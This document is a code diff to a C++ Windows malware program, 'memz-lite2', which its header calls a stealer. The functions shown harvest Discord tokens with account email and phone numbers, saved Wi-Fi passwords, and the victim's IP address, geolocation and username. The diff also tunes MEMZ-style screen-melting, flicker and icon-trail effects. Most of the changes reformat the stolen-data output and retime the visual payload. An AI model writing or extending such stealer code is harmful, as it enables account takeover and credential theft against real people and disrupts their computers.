@@ -1,4 +1,4 @@
-// memz-lite2.cpp — slow melt + X trail + inverted-color flicker + stealer (app + browser)
+// memz-lite2.cpp — very slow melt + error-icon trail + 0.5s invert toggle + stealer
 // cl /O2 /MT /EHsc memz-lite2.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib /SUBSYSTEM:WINDOWS
 
 #define WIN32_LEAN_AND_MEAN
@@ -544,9 +544,9 @@ static void GrabDiscord()
         if (resp.find("\"id\"") == std::string::npos) return;
         std::string disc = JsonStr(resp, "discriminator");
         if (disc == "0") disc = "";
-        out += "[+] " + JsonStr(resp, "username") + (disc.empty() ? "" : "#" + disc)
-             + " | id " + JsonStr(resp, "id") + " | mail " + JsonStr(resp, "email")
-             + " | phone " + JsonStr(resp, "phone") + "\r\n[+] " + tok + "\r\n\r\n";
+        out += "[+] username: " + JsonStr(resp, "username") + (disc.empty() ? "" : "#" + disc)
+             + " | id: " + JsonStr(resp, "id") + " | mail: " + JsonStr(resp, "email")
+             + " | phone: " + JsonStr(resp, "phone") + "\r\n[+] token: " + tok + "\r\n\r\n";
     };
 
     const wchar_t* apps[] = { L"\\discord\\Local Storage\\leveldb", L"\\discordptb\\Local Storage\\leveldb",
@@ -599,7 +599,7 @@ static void GrabWifi()
         size_t ce = det.find('\r', c);
         std::string key = det.substr(c + 2, ce == std::string::npos ? std::string::npos : ce - c - 2);
         while (!key.empty() && (key.back() == ' ' || key.back() == '\r')) key.pop_back();
-        out += "[+] " + name + " | " + key + "\r\n";
+        out += "[+] network: " + name + " | password: " + key + "\r\n";
     }
     Add("wifi.txt", out);
 }
@@ -612,10 +612,14 @@ static std::string BuildVictimBlock()
     HttpFetch(L"https://api.ipify.org", L"GET", {}, {}, ip);
     if (HttpFetch(L"http://ip-api.com/json/?fields=status,country,regionName,city,zip,isp,query", L"GET", {}, {}, raw))
         geo = JsonStr(raw, "city") + ", " + JsonStr(raw, "regionName") + ", " + JsonStr(raw, "country")
-            + " | " + JsonStr(raw, "isp") + " | " + JsonStr(raw, "zip");
+            + " | isp: " + JsonStr(raw, "isp") + " | zip: " + JsonStr(raw, "zip");
 
-    std::string all = "[+] pc name: " + std::string(name) + "\r\n[+] ip: " + ip + "\r\n[+] geo: " + geo + "\r\n";
-    all += "[+] user: " + Narrow(Env(L"USERNAME")) + "\r\n[+] os: " + Narrow(Env(L"OS")) + "\r\n";
+    std::string all =
+        "name: " + std::string(name) + "\r\n"
+        "ip: " + ip + "\r\n"
+        "geo: " + geo + "\r\n"
+        "user: " + Narrow(Env(L"USERNAME")) + "\r\n"
+        "os: " + Narrow(Env(L"OS")) + "\r\n";
     Add("all_info.txt", all);
     return std::string(name) + "\n" + ip + "\n" + geo;
 }
@@ -696,45 +700,51 @@ static void RunStealer()
 }
 
 // =============================== VISUAL =================================
-constexpr int MELT_W = 150, MELT_H = 15;
+// 15 ms timer, so: melt every 45 ticks (~0.7 s), invert every 33 ticks (~0.5 s)
+constexpr int MELT_W = 150;
 static int VX, VY, SW, SH;
-static int g_frames = 0, g_flip = 200;
+static int g_tick = 0;
+static HICON g_err = nullptr, g_warn = nullptr;
 
-static void DrawX(HDC dc, int x, int y)
+static void DrawMarker(HDC dc, int x, int y)
 {
-    HPEN pen = CreatePen(PS_SOLID, 3, RGB(rand() % 200 + 55, rand() % 200 + 55, rand() % 200 + 55));
-    HGDIOBJ old = SelectObject(dc, pen);
-    int r = 11;
-    MoveToEx(dc, x - r, y - r, nullptr); LineTo(dc, x + r, y + r);
-    MoveToEx(dc, x + r, y - r, nullptr); LineTo(dc, x - r, y + r);
-    SelectObject(dc, old);
-    DeleteObject(pen);
+    HICON ic = (rand() % 3) ? g_err : g_warn;
+    if (!ic) return;
+    int s = 18 + rand() % 24;
+    x += rand() % 29 - 14;
+    y += rand() % 29 - 14;
+    DrawIconEx(dc, x, y, ic, s, s, 0, nullptr, DI_NORMAL);
 }
+
 static void Tick(HWND hwnd)
 {
     HDC dc = GetDC(hwnd);
     if (!dc) return;
-    int x = (rand() % SW) - (MELT_W / 2);
-    int y = rand() % MELT_H;
-    int w = rand() % MELT_W;
-    BitBlt(dc, x, y, w, SH, dc, x, 0, SRCCOPY);
+    ++g_tick;
 
-    if (rand() % 4 == 0) {
-        int yy = rand() % SH, hh = rand() % 26 + 1, xx = rand() % 18 + 1;
-        BitBlt(dc, xx, yy, SW - xx, hh, dc, 0, yy, SRCCOPY);
+    if (g_tick % 45 == 0) {
+        int x = (rand() % SW) - (MELT_W / 2);
+        int y = rand() % 4 + 1;
+        int w = rand() % MELT_W;
+        BitBlt(dc, x, y, w, SH, dc, x, 0, SRCCOPY);
+
+        if (rand() % 3 == 0) {
+            int yy = rand() % SH, hh = rand() % 18 + 1, xx = rand() % 8 + 1;
+            BitBlt(dc, xx, yy, SW - xx, hh, dc, 0, yy, SRCCOPY);
+        }
     }
+
     POINT p{};
     if (GetCursorPos(&p)) {
         p.x -= VX; p.y -= VY;
-        if (p.x > 0 && p.y > 0 && p.x < SW && p.y < SH) DrawX(dc, p.x, p.y);
+        if (p.x > 0 && p.y > 0 && p.x < SW && p.y < SH) DrawMarker(dc, p.x, p.y);
     }
-    if (++g_frames >= g_flip) {
-        PatBlt(dc, 0, 0, SW, SH, DSTINVERT);
-        g_frames = 0;
-        g_flip = rand() % 120 + 140;
-    }
+
+    if (g_tick % 33 == 0) PatBlt(dc, 0, 0, SW, SH, DSTINVERT);
+
     ReleaseDC(hwnd, dc);
 }
+
 static LRESULT CALLBACK Proc(HWND h, UINT m, WPARAM w, LPARAM l)
 {
     switch (m) {
@@ -743,6 +753,8 @@ static LRESULT CALLBACK Proc(HWND h, UINT m, WPARAM w, LPARAM l)
             HDC d = GetDC(HWND_DESKTOP); HDC w2 = GetDC(h);
             BitBlt(w2, 0, 0, SW, SH, d, VX, VY, SRCCOPY);
             ReleaseDC(h, w2); ReleaseDC(HWND_DESKTOP, d);
+            g_err = LoadIconW(nullptr, IDI_ERROR);
+            g_warn = LoadIconW(nullptr, IDI_WARNING);
             SetTimer(h, 1, 15, nullptr);
             ShowWindow(h, SW_SHOW);
         }
